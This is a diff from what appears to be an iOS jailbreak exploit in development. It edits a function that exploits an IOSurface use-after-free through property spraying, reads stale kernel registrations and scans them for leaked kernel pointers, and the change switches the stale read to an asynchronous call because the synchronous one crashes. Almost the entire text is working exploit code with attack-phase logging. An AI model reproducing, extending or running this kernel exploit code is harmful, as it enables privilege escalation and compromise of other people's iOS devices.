@@ -47297,36 +47297,11 @@ void iosurface_uaf_propspray(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull don
                 log(@"JB70: HH2 sprayed 64 properties (24B each)");
             }
 
-            // Phase C: Try to read stale registration — if reclaimed, we see spray data
-            uint8_t staleOut[256];
-            memset(staleOut, 0, 256);
-            size_t staleSz = 256;
-            uint64_t sOut[4] = {0};
-            uint32_t sOutC = 4;
-            int rC = sym_call(conn, 17, NULL, 0, regIn, 24, sOut, &sOutC, staleOut, &staleSz);
+            // Phase C: Try to read stale registration via async sel17 (sync crashes)
+            int rC = jb41_callSel(conn, 17, regIn, 24, 1, wp, sym_call, sym_async);
+            hh2_reclaimed = (rC == 0) ? 1 : 0;
 
-            int nonzero = 0;
-            uint64_t *s64 = (uint64_t *)staleOut;
-            for (int j = 0; j < (int)(staleSz / 8) && j < 32; j++) {
-                if (s64[j] != 0) nonzero++;
-                if (s64[j] > 0xffff000000000000ULL && s64[j] != 0xffffffffffffffffULL) {
-                    hh2_kptrs++;
-                    if (hh2_leaked == 0) hh2_leaked = s64[j];
-                }
-            }
-
-            // Also check scalar outputs
-            for (int j = 0; j < 4; j++) {
-                if (sOut[j] > 0xffff000000000000ULL && sOut[j] != 0xffffffffffffffffULL) {
-                    hh2_kptrs++;
-                    if (hh2_leaked == 0) hh2_leaked = sOut[j];
-                }
-            }
-
-            hh2_reclaimed = (nonzero > 0) ? 1 : 0;
-
-            log([NSString stringWithFormat:@"JB70: HH2 rC=0x%x staleSz=%zu nonzero=%d kptrs=%d s0=0x%llx s1=0x%llx",
-                 (unsigned)rC, staleSz, nonzero, hh2_kptrs, s64[0], s64[1]]);
+            log([NSString stringWithFormat:@"JB70: HH2 rC=0x%x reclaimed=%d", (unsigned)rC, hh2_reclaimed]);
 
             // Cleanup registration
             jb41_callSel(conn, 18, regIn, 24, 0, wp, sym_call, sym_async);
@@ -47381,32 +47356,10 @@ void iosurface_uaf_propspray(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull don
                 log(@"JB70: HH3 sprayed 256 properties across 8 surfaces");
             }
 
-            // Read stale
-            uint8_t staleOut[256];
-            memset(staleOut, 0, 256);
-            size_t staleSz = 256;
-            uint64_t sOut[4] = {0};
-            uint32_t sOutC = 4;
-            int rD = sym_call(conn, 17, NULL, 0, regIn, 24, sOut, &sOutC, staleOut, &staleSz);
+            // Read stale via async sel17 (sync crashes)
+            int rD = jb41_callSel(conn, 17, regIn, 24, 1, wp, sym_call, sym_async);
 
-            uint64_t *s64 = (uint64_t *)staleOut;
-            int nonzero = 0;
-            for (int j = 0; j < (int)(staleSz / 8) && j < 32; j++) {
-                if (s64[j] != 0) nonzero++;
-                if (s64[j] > 0xffff000000000000ULL && s64[j] != 0xffffffffffffffffULL) {
-                    hh3_kptrs++;
-                    if (hh3_leaked == 0) hh3_leaked = s64[j];
-                }
-            }
-            for (int j = 0; j < 4; j++) {
-                if (sOut[j] > 0xffff000000000000ULL && sOut[j] != 0xffffffffffffffffULL) {
-                    hh3_kptrs++;
-                    if (hh3_leaked == 0) hh3_leaked = sOut[j];
-                }
-            }
-
-            log([NSString stringWithFormat:@"JB70: HH3 rD=0x%x nonzero=%d kptrs=%d s0=0x%llx s1=0x%llx",
-                 (unsigned)rD, nonzero, hh3_kptrs, s64[0], s64[1]]);
+            log([NSString stringWithFormat:@"JB70: HH3 rD=0x%x", (unsigned)rD]);
 
             jb41_callSel(conn, 18, regIn, 24, 0, wp, sym_call, sym_async);
 
